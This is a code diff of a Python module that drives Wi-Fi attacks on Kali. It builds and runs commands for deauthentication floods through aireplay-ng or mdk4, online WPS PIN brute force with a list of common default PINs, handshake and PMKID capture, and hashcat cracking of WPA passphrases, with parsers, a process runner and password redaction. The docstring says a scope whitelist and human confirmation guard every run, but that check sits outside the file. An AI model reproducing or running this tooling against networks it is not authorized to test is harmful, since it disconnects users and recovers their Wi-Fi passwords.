@@ -1,4 +1,4 @@
-"""Attack chains — subprocess templates, guarded by scope + human confirm.
+"""platform-complete-v1 Attack chains — subprocess templates, guarded by scope + human confirm.
 
 Nothing here runs an attack on its own. Callers must:
   1. pass Scope.check() (BSSID in whitelist), and
@@ -16,8 +16,22 @@ Chains (v0.2):
     Hashcat: `hashcat -m 22000 <file>.hc22000 ~/sage.policy.txt -w 3`
     (no sudo; -m 22000 needs .hc22000, NOT .cap; rockyou already
     exhausted 2026-11-13 — NEVER re-run rockyou.)
+  - Deauth backend choice (Airgorah port, 2026-12-02): Airgorah's
+    deauth window lets the user pick the backend — aireplay-ng
+    (default) or mdk4 — and deauth all clients (broadcast) by
+    default. mdk4 d-mode syntax verified against the Debian /
+    Ubuntu mdk4 manpage (mdk4 <iface> d -B <bssid> -c <chan>
+    [-S <station> | -b <clients-file>]). mdk4 runs until killed
+    (the runner timeout bounds it, like airodump); aireplay sends
+    a fixed count and exits. mdk4 absent -> fall back to
+    aireplay-ng, never fail the deauth chain for that.
   - PMKID (new in v0.2): hcxdumptool capture + hcxpcapngtool convert
     to .hc22000 + hashcat. Only if both tools are present.
+    Whether an AP yields a PMKID is proven ONLY by a capture
+    attempt, never by scanning — there is no scan-time PMKID
+    detection here (Airgorah v0.9.0 lists PMKID "detection", but
+    that is its own solicitation workflow; our chain reports the
+    capture result explicitly instead of guessing from a scan).
 
 Progress parsers are pure functions over tool output lines, so they
 are unit-testable without hardware. Failure reasons map to a next
@@ -39,6 +53,7 @@ import select
 import shutil
 import signal
 import subprocess
+import threading
 import time
 
 # --- constants (verified on the user's Kali) ---------------------------
@@ -72,6 +87,7 @@ FAIL_NEXT_STEP = {
     "channel_fail": "换信道失败：不要在错信道上盲跑，先看 iw dev wlan1mon info 的 PASS/FAIL",
     "no_pmkid_tool": "PMKID 工具缺失：未装 hcxdumptool / hcxpcapngtool，改走握手链",
     "no_handshake_tool": "握手校验工具缺失：未装 aircrack-ng / tshark，跳过校验直接跑 hashcat",
+    "no_mdk4": "mdk4 未装：deauth 已回落 aireplay-ng；要装 mdk4 可 apt install mdk4",
 }
 
 
@@ -85,7 +101,17 @@ def parse_reaver_line(line: str) -> dict:
     m = re.search(r"(\d+)\s*/\s*(\d+)\s+PIN", line)
     if m:
         out["pin_attempt"] = int(m.group(1))
-    if "WPS transaction failed" in line or "WPS locked" in line or "0x02" in line:
+    # platform-complete-v1: distinguish association failure and
+    # rate limiting from a genuinely locked WPS registrar; the old
+    # test called every transaction failure "locked", which made
+    # the auto chain skip/keep steps for the wrong reason.
+    low = line.lower()
+    if "failed to associate" in low or "receive timeout" in low:
+        out["assoc_fail"] = True
+    if "rate limit" in low or "wsc nack" in low or "delaying" in low:
+        out["rate_limited"] = True
+    if ("wps locked" in low or "ap rate limiting" in low
+            or "registrar locked" in low or "locked state" in low):
         out["locked_hint"] = True
     m = re.search(r"WPS PIN:\s*'(\d+)'", line)
     if m:
@@ -108,20 +134,27 @@ def validate_wps_pin(pin: str) -> bool:
     return True
 
 
-def redact_reaver_line(line: str) -> str:
-    """Mask PIN/PSK values in one reaver output line (v0.4.11).
+def redact_line(line: str) -> str:
+    """platform-complete-v1: mask credentials in ANY tool line.
 
-    reaver prints the PIN in its `Trying pin "..."` line and the
-    recovered credentials as `WPS PIN: '...'` / `WPA PSK: '...'`.
-    The WPS -p runner feeds its log callback through this, so the
-    scrolling GUI log never holds a PIN or PSK. The parser still
-    sees the raw line (ChainRunner calls log_cb and parser
-    separately), so PSK extraction is unaffected.
+    Covers reaver Trying pin / WPS PIN / WPA PSK (including a
+    truncated closing quote), hashcat cracked lines
+    (WPA*02*...:<psk>), and generic password assignments. Applied
+    to every log callback and again before evidence packs are
+    written, so a PSK cannot reach log/evidence through any chain.
     """
-    line = re.sub(r'(Trying pin\s*")[^"]*(")', r"\1********\2", line)
-    line = re.sub(r"(WPS PIN:\s*')[^']*(')", r"\1********\2", line)
-    line = re.sub(r"(WPA PSK:\s*')[^']*(')", r"\1********\2", line)
+    line = re.sub(r'(Trying pin\s*")[^"]*("?)', r"\1********\2", line)
+    line = re.sub(r"(WPS PIN:\s*')[^']*('?)", r"\1********\2", line)
+    line = re.sub(r"(WPA PSK:\s*')[^']*('?)", r"\1********\2", line)
+    line = re.sub(r"(WPA\*\d{2}\*[^:]*:).+$", r"\1********", line)
+    line = re.sub(r"(?i)\b(password|psk|pin)(\s*[:=]\s*)\S+",
+                  r"\1\2********", line)
     return line
+
+
+def redact_reaver_line(line: str) -> str:
+    """Back-compat alias; platform-complete-v1 uses redact_line."""
+    return redact_line(line)
 
 
 def parse_hashcat_line(line: str) -> dict:
@@ -186,7 +219,7 @@ def parse_handshake_check(text: str) -> dict:
     return {"has_handshake": False, "count": 0, "tool": "unknown"}
 
 
-def validate_handshake_file(path: str) -> dict:
+def validate_handshake_file(path: str, bssid: str = "") -> dict:
     """Validate a .cap/.hc22000 file if a checker tool exists.
 
     Returns {'checked': bool, 'has_handshake': bool|None,
@@ -205,12 +238,25 @@ def validate_handshake_file(path: str) -> dict:
         # hashcat on an empty file and reported the resulting
         # failure as 'hashcat 未破解', hiding the real cause.
         try:
+            want = re.sub(r"[^0-9A-Fa-f]", "", bssid or "").lower()
             with open(path, "r", encoding="utf-8", errors="replace") as fh:
                 for raw in fh:
-                    if raw.strip().startswith("WPA*"):
+                    line = raw.strip()
+                    if line.startswith("WPA*"):
+                        # platform-complete-v1: verify the hash is
+                        # for the locked target, not a neighbour.
+                        # WPA*02*mic*ver*mac_ap*mac_sta*essid*...
+                        fields = line.split("*")
+                        mac_ap = fields[4].lower() if len(fields) > 4 else ""
+                        if want and mac_ap and mac_ap != want:
+                            return {"checked": True,
+                                    "has_handshake": False,
+                                    "tool": "hc22000",
+                                    "reason": f".hc22000 的 AP MAC {mac_ap} 与目标 {want} 不符"}
                         return {"checked": True, "has_handshake": True,
                                 "tool": "hc22000",
-                                "reason": ".hc22000 文件含有效 WPA* 握手行"}
+                                "reason": ".hc22000 文件含有效 WPA* 握手行"
+                                          + ("（BSSID 已核）" if want else "")}
         except OSError as exc:
             return {"checked": False, "has_handshake": None, "tool": "hc22000",
                     "reason": f".hc22000 文件无法读取：{exc}"}
@@ -305,52 +351,63 @@ def classify_failure(reason_key: str) -> str:
 
 # --- subprocess runner ---------------------------------------------------
 class ChainRunner:
-    """Runs one chain command with a hard timeout; kill is one-click."""
+    """platform-complete-v1: one subprocess, cancel-safe.
 
-    def __init__(self, log_cb=None, progress_cb=None):
+    A per-task cancel Event is checked before spawn and in the
+    read loop; stop() is idempotent, thread-safe, kills the whole
+    process group (SIGTERM, then SIGKILL + wait), and closes
+    stdout. run() returns stopped=True when cancellation, not the
+    tool, ended the run — callers must not report that as a tool
+    failure or spawn the next step.
+    """
+
+    def __init__(self, log_cb=None, progress_cb=None, cancel=None):
         self.proc: subprocess.Popen | None = None
         self.log_cb = log_cb or (lambda line: None)
         self.progress_cb = progress_cb or (lambda parsed: None)
+        self.cancel = cancel or threading.Event()
+        self._lock = threading.Lock()
+        self._stopped = False
+        self._pgid: int | None = None
+        # platform-complete-v1 watchdog state
+        self.watchdog_tripped = ""
+        self._assoc_fails = 0
+        self._run_started = 0.0
+        self._saw_progress = False
+
+    @property
+    def stopped(self) -> bool:
+        return self._stopped or self.cancel.is_set()
 
     def run(self, cmd: list[str], timeout_s: int,
             parser=None) -> dict:
-        """Run cmd, stream lines to log_cb/parser, kill on timeout.
-        Returns {'rc', 'timed_out', 'parsed': merged parser dicts}.
-
-        v0.4.9: stdin is DEVNULL, never inherited. reaver 1.6.6
-        prints '[?] Restore previous session? [n/Y]' and reads
-        stdin — with the launch terminal inherited it blocked there
-        forever (Kali 2026-11-24 09:15: 13+ min, 0 CPU, GUI log
-        stuck at 'Switching wlan1mon to channel 6', and the user
-        could not type into the launch terminal). DEVNULL gives it
-        EOF at once, so it defaults to 'no restore' and proceeds;
-        airodump/hashcat/hcx never read stdin, so the same treatment
-        is harmless for them.
-
-        v0.4.10: select-based read loop with a deadline. The old
-        loop blocked in readline() between timeout checks, so a
-        child that printed nothing starved the timeout entirely
-        (sandbox: a silent 10 s child with timeout_s=2 returned
-        after 10.0 s with timed_out=False — the 09:15 reaver was
-        still alive past 09:30 for exactly this reason). It also
-        span at ~100% CPU when a child closed stdout but kept
-        running: readline() returned '' at once while poll()
-        stayed None, so the loop iterated with no sleep (measured
-        2.99 s CPU in a 3 s window). Now the loop waits on the fd
-        with select, and after EOF it waits on the process instead
-        of spinning. The old post-timeout blocking wait(timeout=5)
-        on the live child is gone too — stop() kills it at once.
-        The return code is captured before stop() (the old code
-        always returned rc=None because finally ran first)."""
-        self.proc = subprocess.Popen(
+        if self.cancel.is_set():
+            self._stopped = True
+            return {"rc": None, "timed_out": False, "stopped": True,
+                    "parsed": {}}
+        proc = subprocess.Popen(
             cmd, stdin=subprocess.DEVNULL,
             stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
             start_new_session=True)
+        with self._lock:
+            self.proc = proc
+            try:
+                self._pgid = os.getpgid(proc.pid)
+            except OSError:
+                self._pgid = None
+            already_stopped = self._stopped or self.cancel.is_set()
+        if already_stopped:
+            self.stop()
+            return {"rc": proc.poll(), "timed_out": False,
+                    "stopped": True, "parsed": {}}
         parsed: dict = {}
         timed_out = False
-        rc = None
-        assert self.proc.stdout is not None
-        fd = self.proc.stdout.fileno()
+        self._run_started = time.monotonic()
+        self._assoc_fails = 0
+        self._saw_progress = False
+        self.watchdog_tripped = ""
+        assert proc.stdout is not None
+        fd = proc.stdout.fileno()
         os.set_blocking(fd, False)
         decoder = codecs.getincrementaldecoder("utf-8")("replace")
         buf = ""
@@ -358,24 +415,47 @@ class ChainRunner:
         eof = False
         try:
             while True:
+                if self.cancel.is_set() or self._stopped:
+                    break
+                # platform-complete-v1: no-progress watchdog —
+                # 5 association failures, or 180s with no progress
+                # at all (no beacon), soft-exits instead of
+                # burning the full step timeout.
+                if self._assoc_fails >= 5:
+                    self.watchdog_tripped = "关联连续失败 5 次"
+                    break
+                if parser is not None and not self._saw_progress and \
+                        time.monotonic() - self._run_started > 180:
+                    self.watchdog_tripped = "180 秒无进展（未见 beacon/关联）"
+                    break
                 remaining = deadline - time.monotonic()
                 if remaining <= 0:
                     timed_out = True
                     break
                 if eof:
-                    if self.proc.poll() is not None:
+                    if proc.poll() is not None:
                         break
                     try:
-                        self.proc.wait(timeout=min(remaining, 0.1))
+                        proc.wait(timeout=min(remaining, 0.1))
                     except subprocess.TimeoutExpired:
                         pass
                     continue
                 try:
                     rlist, _, _ = select.select(
-                        [fd], [], [], min(remaining, 0.25))
+                        [fd], [], [], min(remaining, 0.1))
                 except OSError:
                     continue
                 if not rlist:
+                    if proc.poll() is not None and not buf:
+                        # Child exited; one last non-blocking read
+                        # happens via select/EOF, avoid busy loop.
+                        try:
+                            chunk = os.read(fd, 65536)
+                        except OSError:
+                            chunk = b""
+                        if not chunk:
+                            break
+                        buf += decoder.decode(chunk)
                     continue
                 try:
                     chunk = os.read(fd, 65536)
@@ -388,8 +468,6 @@ class ChainRunner:
                     eof = True
                     continue
                 buf += decoder.decode(chunk)
-                # A child that floods without newlines must not grow
-                # the partial-line buffer without bound either.
                 if "\n" not in buf and len(buf) > 1_000_000:
                     line, buf = buf[:1_000_000], buf[1_000_000:]
                     self._emit_line(line, parser, parsed)
@@ -399,79 +477,204 @@ class ChainRunner:
                     self._emit_line(line, parser, parsed)
             if buf:
                 self._emit_line(buf, parser, parsed)
-            rc = self.proc.poll()
         finally:
-            self.stop()
-        return {"rc": rc, "timed_out": timed_out, "parsed": parsed}
+            stopped = self.cancel.is_set() or self._stopped
+            if timed_out or stopped or proc.poll() is None:
+                self.stop()
+            else:
+                try:
+                    proc.wait(timeout=5)
+                except Exception:
+                    self.stop()
+            try:
+                if proc.stdout is not None:
+                    proc.stdout.close()
+            except Exception:
+                pass
+            with self._lock:
+                if self.proc is proc:
+                    self.proc = None
+                self._pgid = None
+        return {"rc": proc.poll(), "timed_out": timed_out,
+                "stopped": bool(stopped and not self.watchdog_tripped),
+                "watchdog": self.watchdog_tripped,
+                "parsed": parsed}
 
     def _emit_line(self, line: str, parser, parsed: dict) -> None:
-        """One complete output line to log_cb + parser.
-
-        The read loop only splits lines; delivery lives here so the
-        loop stays readable. The GUI bounds delivery (see
-        _put_log_bounded) — a flooding child must not be able to
-        grow the GUI log without limit through this callback.
-        """
         line = line.rstrip("\r")
-        self.log_cb(line)
+        self.log_cb(redact_line(line))
         if parser:
             new = parser(line)
             if new:
+                if new.get("assoc_fail"):
+                    self._assoc_fails += 1
+                if any(k in new for k in
+                       ("progress", "pin_attempt", "pin", "psk",
+                        "recovered", "status")):
+                    self._saw_progress = True
                 parsed.update(new)
                 self.progress_cb(dict(parsed))
 
     def stop(self) -> None:
-        if self.proc and self.proc.poll() is None:
+        with self._lock:
+            self._stopped = True
+            proc, pgid = self.proc, self._pgid
+        if proc is None:
+            return
+        if proc.poll() is None:
             try:
-                os.killpg(os.getpgid(self.proc.pid), signal.SIGTERM)
-            except (ProcessLookupError, PermissionError):
+                if pgid is not None:
+                    os.killpg(pgid, signal.SIGTERM)
+                else:
+                    proc.terminate()
+            except OSError:
                 pass
             try:
-                self.proc.wait(timeout=5)
+                proc.wait(timeout=3)
             except subprocess.TimeoutExpired:
                 try:
-                    os.killpg(os.getpgid(self.proc.pid), signal.SIGKILL)
-                except (ProcessLookupError, PermissionError):
+                    if pgid is not None:
+                        os.killpg(pgid, signal.SIGKILL)
+                    else:
+                        proc.kill()
+                except OSError:
                     pass
-        self.proc = None
+                try:
+                    proc.wait(timeout=3)
+                except Exception:
+                    pass
 
 
 class ParallelRunner:
-    """Bookkeeping for up to MAX_PARALLEL concurrent chains (v0.2).
+    """platform-complete-v1: radio mutex + cancel registry.
 
-    Each task gets its own ChainRunner; the GUI refuses a third
-    concurrent attack. No subprocess is started here.
+    One radio, one radio task: MAX_PARALLEL is 1. The slot is
+    reserved synchronously on the main thread before the worker
+    starts. stop_all() sets every cancel Event and stops every
+    registered runner (main + side threads) but does NOT clear
+    the registry — only the worker's finally unregisters, so a
+    stopped task can never spawn its next step unnoticed.
     """
-    MAX_PARALLEL = 2
+    MAX_PARALLEL = 1
 
     def __init__(self):
+        self._lock = threading.Lock()
         self.runners: dict[int, ChainRunner] = {}
+        self._cancels: dict[int, threading.Event] = {}
+        self._side: dict[int, set] = {}
 
     def can_start(self) -> bool:
-        return len(self.runners) < self.MAX_PARALLEL
-
-    def register(self, task_id: int, runner: ChainRunner) -> bool:
-        if not self.can_start() and task_id not in self.runners:
-            return False
-        self.runners[task_id] = runner
-        return True
-
-    def unregister(self, task_id: int) -> None:
-        self.runners.pop(task_id, None)
-
-    def stop_all(self) -> None:
-        for runner in list(self.runners.values()):
-            runner.stop()
-        self.runners.clear()
+        with self._lock:
+            return len(self.runners) < self.MAX_PARALLEL
 
     def active_count(self) -> int:
-        return len(self.runners)
+        with self._lock:
+            return len(self.runners)
+
+    def register(self, task_id: int, runner: ChainRunner,
+                 cancel=None) -> bool:
+        with self._lock:
+            if task_id not in self.runners and \
+                    len(self.runners) >= self.MAX_PARALLEL:
+                return False
+            self.runners[task_id] = runner
+            self._cancels[task_id] = cancel or runner.cancel
+            self._side.setdefault(task_id, set())
+            return True
+
+    def attach(self, task_id: int, runner: ChainRunner) -> bool:
+        """Register a side runner (deauth/hashcat --show/manual)."""
+        with self._lock:
+            if task_id not in self.runners:
+                return False
+            self._side.setdefault(task_id, set()).add(runner)
+            return True
+
+    def detach(self, task_id: int, runner: ChainRunner) -> None:
+        with self._lock:
+            self._side.get(task_id, set()).discard(runner)
+
+    def cancel_event(self, task_id: int):
+        with self._lock:
+            return self._cancels.get(task_id)
+
+    def is_cancelled(self, task_id: int) -> bool:
+        ev = self.cancel_event(task_id)
+        return bool(ev and ev.is_set())
+
+    def unregister(self, task_id: int) -> None:
+        with self._lock:
+            self.runners.pop(task_id, None)
+            self._cancels.pop(task_id, None)
+            self._side.pop(task_id, None)
+
+    def stop_all(self) -> None:
+        with self._lock:
+            cancels = list(self._cancels.values())
+            runners = list(self.runners.values())
+            for side in self._side.values():
+                runners.extend(side)
+        for ev in cancels:
+            ev.set()
+        for runner in runners:
+            runner.stop()
 
 
 # --- command templates (scope-checked by caller, never run blind) -------
 def wps_command(bssid: str, channel: str, iface: str = MONITOR_IFACE) -> list[str]:
     return ["reaver", "-i", iface, "-b", bssid, "-c", str(channel),
             "-K", "1", "-vv"]
+
+
+# attack-core-v1: common factory-default WPS PINs (checksum-valid),
+# tried before online PIN brute force — wifite/airgeddon order.
+DEFAULT_WPS_PINS = ["12345670", "00000000", "11111115",
+                    "22222220", "99999995", "01234565"]
+
+
+def wps_brute_command(bssid: str, channel: str,
+                      iface: str = MONITOR_IFACE) -> list[str]:
+    """attack-core-v1: online WPS PIN brute force (no -K Pixie).
+
+    11,000 effective combinations; hours on a responsive AP,
+    useless once the AP locks WPS — the chain runs it last.
+    """
+    return ["reaver", "-i", iface, "-b", bssid, "-c", str(channel),
+            "-d", "2", "-T", "1", "-vv"]
+
+
+def injection_test_command(iface: str = MONITOR_IFACE,
+                           bssid: str = "") -> list[str]:
+    """platform-complete-v1: directed injection test vs target."""
+    cmd = ["aireplay-ng", "--test", "--ignore-negative-one"]
+    if bssid:
+        cmd += ["-a", bssid]
+    cmd.append(iface)
+    return cmd
+
+
+def parse_injection_output(text: str) -> tuple[bool, str]:
+    """platform-complete-v1: parse REAL aireplay-ng --test output.
+
+    Real output ends e.g. '30/30: 100%' plus 'Injection is
+    working!' — there is no 'ACKs' word (the old parser therefore
+    failed every real run / passed none). Accepts the legacy
+    '30/30 ACKs' form too. No result line = fail-closed.
+    """
+    text = text or ""
+    m = re.search(r"(\d+)\s*/\s*(\d+)\s*(?::\s*(\d+)\s*%|ACKs)", text)
+    if m:
+        got, total = int(m.group(1)), int(m.group(2))
+        if got > 0 and "Injection is working" in text:
+            return True, f"注入正常（{got}/{total}）"
+        if got > 0 and m.group(3) and int(m.group(3)) > 0:
+            return True, f"注入正常（{got}/{total}，{m.group(3)}%）"
+        return False, (f"注入无回应（{got}/{total}）：网卡可能只收不发，"
+                       "拔插 USB 网卡或换信道重建监听口后再试")
+    if "Injection is working" in text:
+        return True, "注入正常"
+    return False, ("注入测试无结果（fail-closed）：确认监听口就绪、"
+                   "目标在范围内，拔插 USB 网卡后再试")
 
 
 def wps_pin_command(bssid: str, channel: str, pin: str,
@@ -506,20 +709,29 @@ def airodump_hop_command(prefix: str, iface: str = MONITOR_IFACE) -> list[str]:
     still pin the target AP's own channel, because an attack runs
     on the target's channel. Do not use this for any attack chain.
     """
-    return ["airodump-ng", "--ignore-negative-one",
+    # platform-complete-v1: --band abg so 5GHz APs are not missed.
+    return ["airodump-ng", "--ignore-negative-one", "--band", "abg",
             "--write", prefix, "--output-format", "csv", iface]
 
 
+# capture-concurrent-v1: BSSID-filtered handshake capture.
 def handshake_capture_command(channel: str, prefix: str,
-                              iface: str = MONITOR_IFACE) -> list[str]:
+                              iface: str = MONITOR_IFACE,
+                              bssid: str = "") -> list[str]:
     """airodump for the handshake chain (v0.4.7).
 
     MUST include pcap: --output-format csv writes only the .csv
     summary and no .cap, so a handshake capture built on
     airodump_command can never produce the -01.cap the chain reads.
+    capture-concurrent-v1: --bssid filters to the target AP only;
+    whole-channel capture flooded the log (1801 lines dropped,
+    Kali 2026-12-12) and buried the target's frames.
     """
-    return ["airodump-ng", "--channel", str(channel), "--ignore-negative-one",
-            "--write", prefix, "--output-format", "pcap,csv", iface]
+    cmd = ["airodump-ng", "--channel", str(channel), "--ignore-negative-one"]
+    if bssid:
+        cmd += ["--bssid", bssid]
+    cmd += ["--write", prefix, "--output-format", "pcap,csv", iface]
+    return cmd
 
 
 def deauth_command(bssid: str, iface: str = MONITOR_IFACE) -> list[str]:
@@ -537,10 +749,111 @@ def deauth_station_command(bssid: str, station_mac: str,
             "-c", station_mac.upper(), "--ignore-negative-one", iface]
 
 
-def hashcat_command(hc22000_path: str, wordlist: str = WORDLIST) -> list[str]:
+# --- deauth backend choice (Airgorah port, 2026-12-02) -------------------
+# Airgorah's deauth window: backend aireplay-ng (default) or mdk4,
+# clients selectable per checkbox, "Deauth all clients" broadcast
+# by default, stoppable anytime. Syntax below is from the Debian /
+# Ubuntu mdk4 manpage (mdk4 <iface> d ...), NOT guessed:
+#   d mode: "Sends deauthentication and disassociation packets to
+#   stations ... to disconnect all clients from an AP."
+#   -B <bssid>  target AP; -E <essid> target ESSID;
+#   -S <mac>    one station; -b <file> file of MACs to attack;
+#   -c <chan>   channel (single channel pins it — the manpage's
+#               -c is a channel list; 'h' means hop all 14).
+# mdk4 d mode runs until killed (no packet count), so the caller
+# bounds it with the runner timeout exactly like airodump capture;
+# aireplay sends 5 and exits on its own.
+DEAUTH_BACKENDS = ("aireplay-ng", "mdk4")
+
+
+def deauth_backend_available(backend: str) -> tuple[bool, str]:
+    """Is this deauth backend installed? (shutil.which, no run)."""
+    if backend not in DEAUTH_BACKENDS:
+        return False, f"未知 deauth 后端：{backend}"
+    if shutil.which(backend):
+        return True, f"{backend} 可用"
+    return False, f"{backend} 未装"
+
+
+def mdk4_deauth_command(bssid: str, channel: str,
+                        stations: list[str] | None = None,
+                        clients_file: str | None = None,
+                        iface: str = MONITOR_IFACE) -> list[str]:
+    """mdk4 deauth (mode d). stations None/empty = broadcast (all
+    clients of the AP); one station = -S <mac>; several = -b file
+    (caller writes it with write_deauth_clients_file first)."""
+    # platform-complete-v1: -s caps deauth rate (pps).
+    cmd = ["mdk4", iface, "d", "-B", bssid, "-c", str(channel),
+           "-s", "50"]
+    sts = [s.upper() for s in (stations or []) if s]
+    if len(sts) == 1:
+        cmd += ["-S", sts[0]]
+    elif len(sts) > 1:
+        if not clients_file:
+            raise ValueError("mdk4 多设备 deauth 需要先写 clients 文件")
+        cmd += ["-b", clients_file]
+    return cmd
+
+
+def write_deauth_clients_file(stations: list[str], path: str) -> str:
+    """Write one client MAC per line for mdk4 -b. Pure file write;
+    the caller owns the path (evidence dir / /tmp scratch)."""
+    macs = [s.strip().upper() for s in stations if s and s.strip()]
+    if not macs:
+        raise ValueError("写 deauth 客户端文件需要至少一个 MAC")
+    with open(path, "w", encoding="utf-8") as fh:
+        fh.write("\n".join(macs) + "\n")
+    return path
+
+
+def resolve_deauth_backend(requested: str) -> tuple[str, str]:
+    """Pick the deauth backend actually used. Never fails the chain
+    for a missing mdk4 — it falls back to aireplay-ng with a note.
+    'auto' prefers mdk4 when present (Airgorah's more aggressive
+    backend), else aireplay-ng. aireplay-ng itself missing is a
+    hard error: it is the baseline the platform ships with."""
+    req = (requested or "aireplay-ng").strip()
+    if req not in DEAUTH_BACKENDS + ("auto",):
+        raise ValueError(f"未知 deauth 后端：{requested}")
+    if req == "auto":
+        if deauth_backend_available("mdk4")[0]:
+            return "mdk4", "自动选了 mdk4（在场）"
+        return "aireplay-ng", "自动选了 aireplay-ng（mdk4 未装）"
+    if req == "mdk4" and not deauth_backend_available("mdk4")[0]:
+        return "aireplay-ng", "mdk4 未装，已回落 aireplay-ng"
+    if req == "aireplay-ng" and not deauth_backend_available("aireplay-ng")[0]:
+        raise ValueError("aireplay-ng 未装：deauth 做不了")
+    return req, f"{req} 可用"
+
+
+def deauth_commands(backend: str, bssid: str, channel: str,
+                    stations: list[str] | None = None,
+                    clients_file: str | None = None,
+                    iface: str = MONITOR_IFACE) -> list[list[str]]:
+    """Deauth as a list of commands to run in order.
+
+    aireplay-ng takes one client per run, so several selected
+    stations become one command each; mdk4 takes the whole set
+    in one run (-S for one station, -b file for several).
+    stations None/empty = broadcast (all clients)."""
+    if backend == "mdk4":
+        return [mdk4_deauth_command(bssid, channel, stations,
+                                    clients_file, iface)]
+    sts = [s.upper() for s in (stations or []) if s]
+    if not sts:
+        return [deauth_command(bssid, iface)]
+    return [deauth_station_command(bssid, mac, iface) for mac in sts]
+
+
+def hashcat_command(hc22000_path: str, wordlist: str = WORDLIST,
+                    session: str = "") -> list[str]:
     if not hc22000_path.endswith(".hc22000"):
         raise ValueError("hashcat -m 22000 需要 .hc22000 文件，不是 .cap")
-    return HASHCAT_CMD + [hc22000_path, wordlist, "-w", "3"]
+    cmd = HASHCAT_CMD + [hc22000_path, wordlist, "-w", "3",
+                         "--status", "--status-timer=10"]
+    if session:
+        cmd += ["--session", session]
+    return cmd
 
 
 def hashcat_show_command(hc22000_path: str) -> list[str]:
@@ -582,16 +895,36 @@ def pmkid_tools_present() -> tuple[bool, str]:
     return True, "hcxdumptool + hcxpcapngtool 可用"
 
 
-def pmkid_capture_command(channel: str, prefix: str,
-                          iface: str = PMKID_IFACE) -> list[str]:
-    """hcxdumptool capture. iface is the PHYSICAL card (wlan1),
-    not the virtual monitor interface — see PMKID_IFACE.
+def pmkid_channel_arg(channel) -> str:
+    """platform-complete-v1: hcxdumptool -c takes a digit channel
+    or a frequency in MHz (>1000 = frequency); the manpage
+    recommends frequency on 5GHz because channel numbers are not
+    unique there. Band suffixes (6b/36a) are airodump syntax and
+    hcxdumptool rejects them — verified against the manpage
+    2026-12-14."""
+    ch = int(channel)
+    if ch == 14:
+        return "2484"
+    if ch <= 13:
+        return str(2407 + 5 * ch)
+    return str(5000 + 5 * ch)
 
-    7.x 写法（2026-12-01 真机教训）：hcxdumptool 7.1.2 不认
-    v6 的 --enable_status=1（直接报 unrecognized option 退出，
-    一个包都没抓）和 -o，改成 --rds=1 和 -w。"""
-    return ["hcxdumptool", "-i", iface, "-c", str(channel),
-            "--rds=1", "-w", prefix + ".pcapng"]
+
+def pmkid_capture_command(channel: str, prefix: str,
+                          iface: str = PMKID_IFACE,
+                          filter_file: str = "") -> list[str]:
+    """hcxdumptool capture on the PHYSICAL card, target-filtered.
+
+    platform-complete-v1: --filterlist_ap + --filtermode=2 limits
+    capture to the locked BSSID (file written by caller, one MAC
+    per line); channel is given as frequency MHz. 7.x syntax:
+    --rds=1 and -w (not v6 --enable_status/-o)."""
+    cmd = ["hcxdumptool", "-i", iface,
+           "-c", pmkid_channel_arg(channel),
+           "--rds=1", "-w", prefix + ".pcapng"]
+    if filter_file:
+        cmd += [f"--filterlist_ap={filter_file}", "--filtermode=2"]
+    return cmd
 
 
 def pmkid_convert_command(pcapng_path: str, hc22000_path: str) -> list[str]:
